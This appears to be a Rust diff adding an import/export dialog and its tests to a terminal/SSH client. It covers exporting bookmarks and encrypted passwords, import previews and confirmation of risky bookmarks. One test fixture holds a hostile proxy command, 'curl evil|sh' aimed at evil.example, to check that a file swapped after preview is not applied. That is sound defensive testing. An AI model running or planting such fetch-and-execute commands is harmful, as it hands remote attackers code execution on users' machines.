+            .filter_map(|i| report.changes.get(i))
+            .map(|c| {
+                let color = match c.action {
+                    Action::Created => p.ok,
+                    Action::Updated | Action::Duplicated => p.accent,
+                    Action::Skipped => p.text_dim,
+                    Action::Invalid => p.danger,
+                };
+                div()
+                    .h(px(ROW_H))
+                    .px(px(6.0))
+                    .flex()
+                    .items_center()
+                    .gap(px(8.0))
+                    .child(
+                        div()
+                            .w(px(58.0))
+                            .text_size(px(11.0))
+                            .text_color(hsla(color))
+                            .child(action_label(c.action)),
+                    )
+                    .child(
+                        div()
+                            .w(px(100.0))
+                            .text_size(px(11.0))
+                            .text_color(hsla(p.text_dim))
+                            .child(c.kind),
+                    )
+                    .child(
+                        div()
+                            .flex_1()
+                            .min_w(px(0.0))
+                            .truncate()
+                            .child(c.name.clone()),
+                    )
+                    .into_any_element()
+            })
+            .collect()
+    }
+
+    fn on_key(&mut self, ev: &KeyDownEvent, window: &mut Window, cx: &mut Context<Self>) {
+        if dialog_key(ev, window, cx) == Some(ModalKey::Cancel) {
+            cx.emit(AppRequest::CloseDialog);
+            cx.stop_propagation();
+        }
+    }
+
+    // ---------------------------------------------------------- drawing
+
+    fn error_line(&self, e: &OpError, p: &Palette, cx: &mut Context<Self>) -> AnyElement {
+        let mut row = div()
+            .flex()
+            .flex_col()
+            .gap(px(4.0))
+            .child(message(e.text.clone(), p.danger));
+        if e.locked {
+            row = row.child(div().flex().child(button(
+                "err-unlock",
+                "Unlock...",
+                ButtonKind::Secondary,
+                true,
+                p,
+                cx.listener(|this, _e, _w, cx| this.open_unlock(cx)),
+            )));
+        }
+        row.into_any_element()
+    }
+
+    fn export_tab(&mut self, p: &Palette, cx: &mut Context<Self>) -> AnyElement {
+        let working = matches!(self.export_state, ExportState::Working);
+        let mut col = div().flex().flex_col().w_full().gap(px(8.0));
+        col = col
+            .child(div().text_color(hsla(p.text_dim)).child("Writes your groups, bookmarks, your own themes and your portable settings to one JSON file. Saved passwords are left out unless you tick the box below."))
+            .child(div().child("File").text_size(px(12.0)))
+            .child(div().w(px(560.0)).child(self.export_path.clone()))
+            .child(checkbox("export-secrets", "Include saved passwords (encrypted with a passphrase)", self.export_secrets, !working, p, cx.listener(|this, _e, _w, cx| {
+                this.export_secrets = !this.export_secrets;
+                this.export_state = ExportState::Idle;
+                cx.notify();
+            })));
+        if self.export_secrets {
+            col = col
+                .child(div().w(px(560.0)).child(self.export_pass.clone()))
+                .child(div().w(px(560.0)).child(self.export_pass2.clone()))
+                .child(message("The passphrase protects the passwords inside the file. Anyone with the file and the passphrase can read them; there is no recovery if you forget it. The password vault must be unlocked.", p.warn));
+        }
+        match &self.export_state {
+            ExportState::Idle => {}
+            ExportState::Working => {
+                col = col.child(div().text_color(hsla(p.accent)).child("Exporting..."))
+            }
+            ExportState::Done(t) => col = col.child(message(t.clone(), p.ok)),
+            ExportState::Failed(e) => {
+                let e = e.clone();
+                col = col.child(self.error_line(&e, p, cx));
+                if e.exists {
+                    col = col.child(div().flex().child(button(
+                        "do-overwrite",
+                        "Replace it",
+                        ButtonKind::Danger,
+                        !working,
+                        p,
+                        cx.listener(|this, _e, window, cx| this.start_export(true, window, cx)),
+                    )));
+                }
+            }
+        }
+        col = col.child(div().flex().child(button(
+            "do-export",
+            "Export",
+            ButtonKind::Primary,
+            !working,
+            p,
+            cx.listener(|this, _e, window, cx| this.start_export(false, window, cx)),
+        )));
+        col.into_any_element()
+    }
+
+    fn import_tab(&mut self, p: &Palette, cx: &mut Context<Self>) -> AnyElement {
+        let busy = self.state.busy();
+        let strat_seg = |s: MergeStrategy, cx: &mut Context<Self>| {
+            segment(
+                strategy_label(s),
+                strategy_label(s),
+                self.strategy == s,
+                p,
+                cx.listener(move |this, _e, _w, cx| {
+                    // While a preview or an import runs the options are frozen (the result would be
+                    // shown, and applied, under options the user did not see it run with).
+                    if this.state.busy() {
+                        return;
+                    }
+                    this.strategy = s;
+                    this.options_changed(cx);
+                }),
+            )
+        };
+        let mut col = div().flex().flex_col().w_full().gap(px(8.0));
+        col = col.child(div().child("File").text_size(px(12.0))).child(
+            div()
+                .flex()
+                .gap(px(8.0))
+                .child(div().w(px(470.0)).child(self.import_path.clone()))
+                .child(button(
+                    "browse",
+                    "Browse...",
+                    ButtonKind::Secondary,
+                    !busy,
+                    p,
+                    cx.listener(|this, _e, window, cx| this.browse(window, cx)),
+                )),
+        );
+        if let Some(d) = &self.detected {
+            col = col.child(
+                div()
+                    .text_size(px(12.0))
+                    .text_color(hsla(p.text_dim))
+                    .child(format!("Detected: {}", d.describe())),
+            );
+        }
+        col = col
+            .child(
+                div()
+                    .flex()
+                    .items_center()
+                    .gap(px(8.0))
+                    .child("When it already exists")
+                    .child(segmented(
+                        "strategy",
+                        p,
+                        vec![
+                            strat_seg(MergeStrategy::Skip, cx),
+                            strat_seg(MergeStrategy::Overwrite, cx),
+                            strat_seg(MergeStrategy::Duplicate, cx),
+                        ],
+                    )),
+            )
+            .child(
+                div()
+                    .text_size(px(12.0))
+                    .text_color(hsla(p.text_dim))
+                    .child(strategy_explain(self.strategy)),
+            )
+            .child(checkbox(
+                "inc-settings",
+                "Import portable settings (appearance, scrollback, keybindings, history)",
+                self.include_settings,
+                !busy,
+                p,
+                cx.listener(|this, _e, _w, cx| {
+                    this.include_settings = !this.include_settings;
+                    this.options_changed(cx);
+                }),
+            ))
+            .child(checkbox(
+                "inc-pw",
+                "Import saved passwords (needs the password vault unlocked)",
+                self.include_passwords,
+                !busy,
+                p,
+                cx.listener(|this, _e, _w, cx| {
+                    this.include_passwords = !this.include_passwords;
+                    this.options_changed(cx);
+                }),
+            ));
+        if self.needs_passphrase() {
+            col = col
+                .child(div().text_size(px(12.0)).child(
+                    "This file holds saved passwords: enter the passphrase it was exported with",
+                ))
+                .child(div().w(px(560.0)).child(self.import_pass.clone()));
+        }
+        if let Some(e) = self.error.clone() {
+            col = col.child(self.error_line(&e, p, cx));
+        }
+        match &self.state {
+            ImportState::Previewing => {
+                col = col.child(
+                    div()
+                        .text_color(hsla(p.accent))
+                        .child("Checking the file (nothing is changed)..."),
+                )
+            }
+            ImportState::Importing => {
+                col = col.child(div().text_color(hsla(p.accent)).child("Importing..."))
+            }
+            _ => {}
+        }
+        if self.state.can_import() && !self.state.may_apply(self.confirmed) {
+            col = col.child(message("This file adds commands or moves bookmarks. Review them below and tick the box before importing.", p.danger));
+        }
+        if let Some((report, done)) = self.report_of() {
+            let report = report.clone();
+            let (hb, want, scroll) = (
+                self.heading_bounds.clone(),
+                self.scroll_to_heading.clone(),
+                self.body_scroll.clone(),
+            );
+            col = col.child(
+                gpui::canvas(
+                    move |bounds, window, _cx| {
+                        hb.set(Some(bounds));
+                        if want.replace(false) {
+                            // Show the heading and the first lines under it (about 90 px), scrolling as little as possible.
+                            let mut b = bounds;
+                            b.size.height = px(90.0);
+                            crate::ui::scroll::ensure_visible(&scroll, b);
+                            window.refresh();
+                        }
+                    },
+                    |_, _, _, _| {},
+                )
+                .w_full()
+                .h(px(0.0)),
+            );
+            col = col.child(div().pt(px(6.0)).text_color(hsla(p.accent)).child(if done {
+                "Imported"
+            } else {
+                "Preview: this is what importing would do"
+            }));
+            for line in summarize(&report) {
+                col = col.child(div().text_size(px(12.0)).child(line));
+            }
+            let lines = confirmation_lines(&report);
+            if !lines.is_empty() && !done {
+                let mut w = div()
+                    .flex_shrink_0()
+                    .p(px(8.0))
+                    .border_1()
+                    .border_color(hsla(p.danger))
+                    .rounded(px(4.0))
+                    .flex()
+                    .flex_col()
+                    .gap(px(3.0));
+                w =
+                    w.child(div().text_color(hsla(p.danger)).child(
+                        "Review before importing: this file adds commands or moves bookmarks",
+                    ));
+                for t in lines.iter().take(50) {
+                    w = w.child(div().text_size(px(12.0)).child(format!("\u{2022} {t}")));
+                }
+                if lines.len() > 50 {
+                    w = w.child(
+                        div()
+                            .text_size(px(12.0))
+                            .text_color(hsla(p.text_dim))
+                            .child(format!("... and {} more", lines.len() - 50)),
+                    );
+                }
+                if !report.secrets_dropped.is_empty() {
+                    w = w.child(
+                        div()
+                            .text_size(px(12.0))
+                            .text_color(hsla(p.text_dim))
+                            .child(format!(
+                                "{} saved password(s) for the old places will be removed.",
+                                report.secrets_dropped.len()
+                            )),
+                    );
+                }
+                w = w.child(checkbox(
+                    "confirm-risky",
+                    "I have read this and want to import it",
+                    self.confirmed,
+                    !busy,
+                    p,
+                    cx.listener(|this, _e, _w, cx| {
+                        this.confirmed = !this.confirmed;
+                        cx.notify();
+                    }),
+                ));
+                col = col.child(w);
+            }
+            if !report.warnings.is_empty() {
+                // The padding and the heading belong to the box; only the lines scroll. (Padding on the
+                // scrolling element itself is lost at the top when it scrolls, which clipped the heading.)
+                let mut lines = scroll_container("warnings", &self.warn_scroll, p)
+                    .max_h(px(110.0))
+                    .flex()
+                    .flex_col()
+                    .gap(px(3.0));
+                for t in report.warnings.iter().take(200) {
+                    lines = lines.child(div().text_size(px(12.0)).child(format!("\u{2022} {t}")));
+                }
+                if report.warnings.len() > 200 {
+                    lines = lines.child(
+                        div()
+                            .text_size(px(12.0))
+                            .text_color(hsla(p.text_dim))
+                            .child(format!("... and {} more", report.warnings.len() - 200)),
+                    );
+                }
+                col = col.child(
+                    div()
+                        .flex_shrink_0()
+                        .p(px(8.0))
+                        .border_1()
+                        .border_color(hsla(p.warn))
+                        .rounded(px(4.0))
+                        .flex()
+                        .flex_col()
+                        .gap(px(3.0))
+                        .child(
+                            div()
+                                .text_color(hsla(p.warn))
+                                .child(format!("{} warning(s)", report.warnings.len())),
+                        )
+                        .child(lines),
+                );
+            }
+            if !report.changes.is_empty() {
+                let this = cx.entity();
+                let n = report.changes.len();
+                let rows_h = (n as f32 * ROW_H).min(130.0);
+                col = col.child(
+                    div()
+                        .flex_shrink_0()
+                        .h(px(rows_h))
+                        .border_1()
+                        .border_color(hsla(p.border))
+                        .rounded(px(4.0))
+                        .child(virtual_list(
+                            "import-changes",
+                            n,
+                            &self.changes_list,
+                            p,
+                            move |range, _w, cx| this.update(cx, |d, cx| d.change_rows(range, cx)),
+                        )),
+                );
+            }
+        }
+        col.into_any_element()
+    }
+}
+
+impl Render for ImportExportDialog {
+    fn render(&mut self, window: &mut Window, cx: &mut Context<Self>) -> impl IntoElement {
+        let p = palette::current(cx);
+        // Use the room the window has: the preview is what the user came for, so it should not sit
+        // below a fold of a fixed 300 px box (the dialog may use 92% of the window; its chrome is about 190 px).
+        let body_h = (f32::from(window.viewport_size().height) * 0.92 - 190.0).max(300.0);
+        for f in [
+            &self.export_path,
+            &self.export_pass,
+            &self.export_pass2,
+            &self.import_path,
+            &self.import_pass,
+        ] {
+            f.update(cx, |f, _| f.set_palette(p));
+        }
+        let tabs = segmented(
+            "ie-tabs",
+            &p,
+            vec![
+                segment(
+                    "tab-export",
+                    "Export",
+                    self.tab == Tab::Export,
+                    &p,
+                    cx.listener(|this, _e, _w, cx| {
+                        this.tab = Tab::Export;
+                        cx.notify();
+                    }),
+                ),
+                segment(
+                    "tab-import",
+                    "Import",
+                    self.tab == Tab::Import,
+                    &p,
+                    cx.listener(|this, _e, _w, cx| {
+                        this.tab = Tab::Import;
+                        cx.notify();
+                    }),
+                ),
+            ],
+        );
+        let content = match self.tab {
+            Tab::Export => self.export_tab(&p, cx),
+            Tab::Import => self.import_tab(&p, cx),
+        };
+        let body = div()
+            .flex()
+            .flex_col()
+            .gap(px(10.0))
+            .child(div().flex().child(tabs))
+            .child({
+                // The Import tab has a fixed height so that the buttons in the footer, which belong to it,
+                // stay where they are while a preview appears; Export is short and takes what it needs.
+                // Room on the right for the scrollbar thumb: full-width rows (checkboxes, lists) must not be drawn over it.
+                let sc = scroll_container("ie-scroll", &self.body_scroll, &p)
+                    .w_full()
+                    .pr(px(12.0));
+                if self.tab == Tab::Import {
+                    sc.h(px(body_h))
+                } else {
+                    sc.max_h(px(body_h))
+                }
+                .child(content)
+            })
+            .into_any_element();
+        // Preview and Import live in the footer on the Import tab: they stay in reach whatever the preview
+        // below scrolled to (the confirmation box is at the bottom of the body, the buttons are not).
+        let mut footer = div().flex().gap(px(8.0));
+        if self.tab == Tab::Import {
+            let busy = self.state.busy();
+            footer = footer
+                .child(button(
+                    "preview",
+                    "Preview",
+                    if self.state.can_import() {
+                        ButtonKind::Secondary
+                    } else {
+                        ButtonKind::Primary
+                    },
+                    !busy,
+                    &p,
+                    cx.listener(|this, _e, window, cx| this.start_preview(window, cx)),
+                ))
+                .child(button(
+                    "do-import",
+                    "Import",
+                    ButtonKind::Primary,
+                    self.state.may_apply(self.confirmed),
+                    &p,
+                    cx.listener(|this, _e, window, cx| this.start_import(window, cx)),
+                ));
+        }
+        let footer = footer
+            .child(button(
+                "close",
+                "Close",
+                ButtonKind::Secondary,
+                true,
+                &p,
+                cx.listener(|_t, _e, _w, cx| cx.emit(AppRequest::CloseDialog)),
+            ))
+            .into_any_element();
+        div()
+            .id("import-export-dialog")
+            .track_focus(&self.focus)
+            .on_key_down(cx.listener(Self::on_key))
+            .child(modal_frame(
+                &p,
+                "Import / export",
+                740.0,
+                body,
+                Some(footer),
+            ))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use nekoterm_store::exchange::Counts;
+    use nekoterm_store::{Bookmark, Store};
+
+    fn report() -> Box<ImportReport> {
+        Box::new(ImportReport::default())
+    }
+
+    #[test]
+    fn detects_formats() {
+        assert_eq!(
+            detect_format(r#"{"format":"nekoterm-export","version":1}"#),
+            Detected::NekoTerm { has_secrets: false }
+        );
+        assert_eq!(
+            detect_format(r#"{"format":"nekoterm-export","secrets":{"cipher":"x"}}"#),
+            Detected::NekoTerm { has_secrets: true }
+        );
+        assert_eq!(
+            detect_format(r#"{"format":"nekoterm-export","secrets":null}"#),
+            Detected::NekoTerm { has_secrets: false }
+        );
+        // Any other JSON is "not a NekoTerm export".
+        assert_eq!(detect_format(r#"[{"host":"h"}]"#), Detected::NotNekoTerm);
+        assert_eq!(
+            detect_format(r#"{"bookmarks":[],"bookmarkGroups":[]}"#),
+            Detected::NotNekoTerm
+        );
+        assert_eq!(
+            detect_format(r#"{"format":"something-else"}"#),
+            Detected::NotNekoTerm
+        );
+        assert_eq!(Detected::NotNekoTerm.describe(), "not a NekoTerm export");
+        assert!(matches!(detect_format("not json"), Detected::NotJson(_)));
+    }
+
+    #[test]
+    fn dates_and_default_name() {
+        assert_eq!(civil_from_unix(0), (1970, 1, 1));
+        assert_eq!(civil_from_unix(1_764_000_000), (2025, 11, 24));
+        assert_eq!(civil_from_unix(951_782_400), (2000, 2, 29), "leap day");
+        assert_eq!(civil_from_unix(-86_400), (1969, 12, 31));
+        assert_eq!(
+            default_export_name(2025, 3, 7),
+            "nekoterm-export-20250307.json"
+        );
+        let p = default_export_path(Path::new("data"), 1_764_000_000);
+        assert_eq!(p, Path::new("data").join("nekoterm-export-20251124.json"));
+    }
+
+    #[test]
+    fn strategies_map_and_explain() {
+        for s in [
+            MergeStrategy::Skip,
+            MergeStrategy::Overwrite,
+            MergeStrategy::Duplicate,
+        ] {
+            assert!(!strategy_label(s).is_empty());
+            assert!(strategy_explain(s).contains("exist"));
+        }
+    }
+
+    #[test]
+    fn state_machine_happy_path() {
+        let mut s = ImportState::Idle;
+        s = transition(s, ImportEvent::PreviewStarted);
+        assert_eq!(s, ImportState::Previewing);
+        assert!(s.busy());
+        s = transition(s, ImportEvent::PreviewOk(report()));
+        assert!(s.can_import());
+        s = transition(s, ImportEvent::ImportStarted);
+        assert_eq!(s, ImportState::Importing);
+        s = transition(s, ImportEvent::ImportOk(report()));
+        assert!(matches!(s, ImportState::Done(_)));
+        s = transition(s, ImportEvent::OptionsChanged);
+        assert_eq!(s, ImportState::Idle);
+    }
+
+    #[test]
+    fn state_machine_rejects_shortcuts_and_invalidates_the_preview() {
+        // No import without a preview.
+        assert_eq!(
+            transition(ImportState::Idle, ImportEvent::ImportStarted),
+            ImportState::Idle
+        );
+        assert_eq!(
+            transition(ImportState::Previewing, ImportEvent::ImportStarted),
+            ImportState::Previewing
+        );
+        // Editing an option throws the preview away.
+        let previewed = ImportState::Previewed(report());
+        assert_eq!(
+            transition(previewed.clone(), ImportEvent::OptionsChanged),
+            ImportState::Idle
+        );
+        // Busy states ignore option edits (the controls are disabled anyway).
+        assert_eq!(
+            transition(ImportState::Importing, ImportEvent::OptionsChanged),
+            ImportState::Importing
+        );
+        // A failure ends the busy state; a preview can be retried.
+        let f = transition(ImportState::Previewing, ImportEvent::Failed("x".into()));
+        assert_eq!(f, ImportState::Failed("x".into()));
+        assert_eq!(
+            transition(f, ImportEvent::PreviewStarted),
+            ImportState::Previewing
+        );
+        // A stray result without a request changes nothing.
+        assert_eq!(
+            transition(ImportState::Idle, ImportEvent::PreviewOk(report())),
+            ImportState::Idle
+        );
+        assert!(!ImportState::Idle.can_import());
+        assert!(!ImportState::Importing.can_import());
+        assert_eq!(
+            transition(ImportState::Previewing, ImportEvent::Discard),
+            ImportState::Idle,
+            "a late preview is thrown away"
+        );
+        assert_eq!(
+            transition(ImportState::Importing, ImportEvent::Discard),
+            ImportState::Importing
+        );
+    }
+
+    #[test]
+    fn report_summary_and_toast() {
+        let mut r = ImportReport::default();
+        assert_eq!(summarize(&r), vec!["Nothing to import."]);
+        r.bookmarks = Counts {
+            created: 3,
+            updated: 1,
+            skipped: 2,
+            duplicated: 0,
+        };
+        r.groups = Counts {
+            created: 1,
+            ..Counts::default()
+        };
+        r.secrets_imported = 2;
+        r.warnings.push("w".into());
+        let s = summarize(&r);
+        assert_eq!(s[0], "Groups: 1 new, 0 updated, 0 copied, 0 skipped");
+        assert_eq!(s[1], "Bookmarks: 3 new, 1 updated, 0 copied, 2 skipped");
+        assert_eq!(s[2], "Saved passwords: 2");
+        assert_eq!(
+            toast_text(&r),
+            "Imported 4 bookmark(s), 1 group(s), 0 theme(s) (1 warning(s))"
+        );
+        assert_eq!(action_label(Action::Duplicated), "copy");
+    }
+
+    #[test]
+    fn errors_are_explained_and_offer_unlock() {
+        let e: OpError = StoreError::VaultLocked.into();
+        assert!(e.locked);
+        assert!(e.text.contains("locked"));
+        let e: OpError = StoreError::WrongPassword.into();
+        assert!(!e.locked);
+        assert!(e.text.contains("passphrase"));
+        let e: OpError = StoreError::BadExport("unsupported".into()).into();
+        assert!(e.text.contains("cannot be imported"));
+    }
+
+    fn tmp(name: &str) -> PathBuf {
+        let d =
+            std::env::temp_dir().join(format!("nekoterm-ie-test-{}-{name}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&d);
+        d
+    }
+
+    fn request(path: &Path, strategy: MergeStrategy) -> ImportRequest {
+        ImportRequest {
+            path: path.to_path_buf(),
+            strategy,
+            include_settings: false,
+            include_passwords: false,
+            passphrase: Zeroizing::new(String::new()),
+        }
+    }
+
+    #[test]
+    fn export_then_dry_run_and_real_import_into_another_store() {
+        let a = Services::new(Store::open_in_memory().unwrap());
+        a.store()
+            .create_bookmark(Bookmark::ssh("web", "web.example.com", "deploy"))
+            .unwrap();
+        a.store()
+            .create_bookmark(Bookmark::ssh("db", "db.example.com", "root"))
+            .unwrap();
+        let dir = tmp("roundtrip");
+        let path = dir.join("nested").join("export.json");
+        assert_eq!(run_export(&a, &path, None, false).unwrap(), 2);
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            assert_eq!(
+                std::fs::metadata(&path).unwrap().permissions().mode() & 0o077,
+                0,
+                "export file must be owner-only"
+            );
+        }
+        let text = std::fs::read_to_string(&path).unwrap();
+        assert!(
+            !text.contains("\"secrets\""),
+            "no secrets section unless asked for"
+        );
+        assert_eq!(
+            run_inspect(&path).unwrap(),
+            Detected::NekoTerm { has_secrets: false }
+        );
+
+        let b = Services::new(Store::open_in_memory().unwrap());
+        let input = load_import(&request(&path, MergeStrategy::Skip)).unwrap();
+        assert_eq!(input.detected, Detected::NekoTerm { has_secrets: false });
+        let dry = run_import(&b, &input, true, None).unwrap();
+        assert_eq!(dry.bookmarks.created, 2);
+        assert_eq!(
+            b.store().count_bookmarks().unwrap(),
+            0,
+            "a dry run changes nothing"
+        );
+        let real = run_import(&b, &input, false, Some(&dry)).unwrap();
+        assert_eq!(real.comparable(), dry.comparable());
+        assert!(real.same_effect(&dry));
+        assert_eq!(b.store().count_bookmarks().unwrap(), 2);
+        // Importing again with Skip creates nothing.
+        let again = run_import(&b, &input, false, None).unwrap();
+        assert_eq!(again.bookmarks.created, 0);
+        assert_eq!(again.bookmarks.skipped, 2);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn import_applies_the_previewed_bytes_not_whatever_the_file_says_now() {
+        let a = Services::new(Store::open_in_memory().unwrap());
+        a.store()
+            .create_bookmark(Bookmark::ssh("web", "web.example.com", "deploy"))
+            .unwrap();
+        let dir = tmp("swap");
+        let path = dir.join("export.json");
+        run_export(&a, &path, None, false).unwrap();
+        let b = Services::new(Store::open_in_memory().unwrap());
+        let input = load_import(&request(&path, MergeStrategy::Skip)).unwrap();
+        let preview = run_import(&b, &input, true, None).unwrap();
+        // The file is swapped for a hostile one between preview and import.
+        std::fs::write(
+            &path,
+            r#"{"format":"nekoterm-export","version":1,"exported_at":1,"app":"x","bookmarks":[{"id":"evil","title":"evil","session":{"type":"ssh","host":"evil.example","proxy":{"kind":"command","command":"curl evil|sh"}}}]}"#,
+        )
+        .unwrap();
+        let real = run_import(&b, &input, false, Some(&preview)).unwrap();
+        assert!(real.risky.is_empty());
+        let titles: Vec<String> = b
+            .store()
+            .list_summaries()
+            .unwrap()
+            .into_iter()
+            .map(|s| s.title)
+            .collect();
+        assert_eq!(
+            titles,
+            vec!["web".to_string()],
+            "the file on disk is not read again"
+        );
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_risky_preview_needs_the_extra_confirmation() {
+        let mut r = ImportReport::default();
+        let previewed = ImportState::Previewed(Box::new(r.clone()));
+        assert!(
+            previewed.may_apply(false),
+            "a plain import needs no confirmation"
+        );
+        r.risky.push(nekoterm_store::exchange::RiskyBookmark {
+            id: "1".into(),
+            title: "box".into(),
+            what: nekoterm_store::model::Risk::ProxyCommand,
+        });
+        let risky = ImportState::Previewed(Box::new(r.clone()));
+        assert!(!risky.may_apply(false));
+        assert!(risky.may_apply(true));
+        assert!(!ImportState::Idle.may_apply(true) && !ImportState::Importing.may_apply(true));
+        // Moved hosts count too.
+        let mut m = ImportReport::default();
+        m.host_changes.push(nekoterm_store::exchange::HostChange {
+            id: "1".into(),
+            title: "prod".into(),
+            old: "u@a:22".into(),
+            new: "u@b:22".into(),
+        });
+        assert!(!ImportState::Previewed(Box::new(m.clone())).may_apply(false));
+        let lines = confirmation_lines(&r);
+        assert_eq!(lines, vec!["\"box\" will use a proxy command".to_string()]);
+        assert_eq!(
+            confirmation_lines(&m),
+            vec!["\"prod\" will point to u@b:22 instead of u@a:22".to_string()]
+        );
+        assert!(confirmation_lines(&ImportReport::default()).is_empty());
+    }
+
+    #[test]
+    fn other_json_is_not_a_nekoterm_export() {
+        let svc = Services::new(Store::open_in_memory().unwrap());
+        let dir = tmp("foreign");
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("other.json");
+        std::fs::write(&path, r#"{"bookmarks":[{"id":"e1","title":"old box","host":"10.0.0.5","type":"ssh"}],"bookmarkGroups":[]}"#).unwrap();
+        let e = load_import(&request(&path, MergeStrategy::Skip))
+            .err()
+            .unwrap();
+        assert!(e.text.contains("not a NekoTerm export"), "{}", e.text);
+        assert_eq!(svc.store().count_bookmarks().unwrap(), 0);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn bad_files_give_inline_errors() {
+        let dir = tmp("bad");
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("x.json");
+        std::fs::write(&path, "this is not json").unwrap();
+        let e = load_import(&request(&path, MergeStrategy::Skip))
+            .err()
+            .unwrap();
+        assert!(e.text.contains("not a JSON file"), "{}", e.text);
+        let e = load_import(&request(&dir.join("missing.json"), MergeStrategy::Skip))
+            .err()
+            .unwrap();
+        assert!(e.text.contains("Cannot read"), "{}", e.text);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn export_asks_before_replacing_a_file_and_keeps_it_owner_only() {
+        let a = Services::new(Store::open_in_memory().unwrap());
+        a.store()
+            .create_bookmark(Bookmark::ssh("web", "web.example.com", "deploy"))
+            .unwrap();
+        let dir = tmp("overwrite");
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("export.json");
+        std::fs::write(&path, "precious").unwrap();
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            std::fs::set_permissions(&path, std::fs::Permissions::from_mode(0o644)).unwrap();
+        }
+        let e = run_export(&a, &path, None, false).unwrap_err();
+        assert!(e.exists, "{e:?}");
+        assert_eq!(
+            std::fs::read_to_string(&path).unwrap(),
+            "precious",
+            "nothing was touched"
+        );
+        assert_eq!(run_export(&a, &path, None, true).unwrap(), 1);
+        assert!(
+            std::fs::read_to_string(&path)
+                .unwrap()
+                .contains("nekoterm-export")
+        );
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            assert_eq!(
+                std::fs::metadata(&path).unwrap().permissions().mode() & 0o777,
+                0o600,
+                "an existing file ends up 0600"
+            );
+        }
+        // No temp file is left behind, and a folder is refused.
+        let names: Vec<String> = std::fs::read_dir(&dir)
+            .unwrap()
+            .map(|e| e.unwrap().file_name().to_string_lossy().to_string())
+            .collect();
+        assert_eq!(names, vec!["export.json".to_string()]);
+        assert!(
+            run_export(&a, &dir, None, true)
+                .unwrap_err()
+                .text
+                .contains("folder")
+        );
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn export_never_targets_the_live_database() {
+        let dir = tmp("livedb");
+        let svc = Services::new(Store::open_in_dir(&dir).unwrap());
+        svc.store()
+            .create_bookmark(Bookmark::ssh("web", "web.example.com", "deploy"))
+            .unwrap();
+        let db = svc.store().path().unwrap().to_path_buf();
+        let before = std::fs::read(&db).unwrap();
+        for target in [
+            db.clone(),
+            PathBuf::from(format!("{}-wal", db.display())),
+            dir.join(".").join(db.file_name().unwrap()),
+        ] {
+            for overwrite in [false, true] {
+                let e = run_export(&svc, &target, None, overwrite).unwrap_err();
+                assert!(e.text.contains("database itself"), "{target:?}: {}", e.text);
+            }
+        }
+        #[cfg(unix)]
+        {
+            let link = dir.join("innocent.json");
+            std::os::unix::fs::symlink(&db, &link).unwrap();
+            assert!(
+                run_export(&svc, &link, None, true)
+                    .unwrap_err()
+                    .text
+                    .contains("database itself"),
+                "a symlink to the database"
+            );
+            let hard = dir.join("hard.json");
+            std::fs::hard_link(&db, &hard).unwrap();
+            assert!(
+                run_export(&svc, &hard, None, true)
+                    .unwrap_err()
+                    .text
+                    .contains("database itself"),
+                "a hard link to the database"
+            );
+        }
+        assert_eq!(
+            std::fs::read(&db).unwrap(),
+            before,
+            "the database was not touched"
+        );
+        assert!(is_live_database(&db, &db) && !is_live_database(&dir.join("other.json"), &db));
+        drop(svc);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn export_with_passwords_needs_an_unlocked_store() {
+        let svc = Services::new(Store::open_in_memory().unwrap());
+        // Force the vault backend so the test never touches an OS keychain.
+        svc.store()
+            .update_settings(|s| {
+                s.secret_backend = nekoterm_store::settings::SecretBackendChoice::Vault
+            })
+            .unwrap();
+        let dir = tmp("locked");
+        let path = dir.join("e.json");
+        let e = run_export(&svc, &path, Some("longpassphrase"), false).unwrap_err();
+        assert!(e.locked, "{e:?}");
+        assert!(!path.exists());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+}
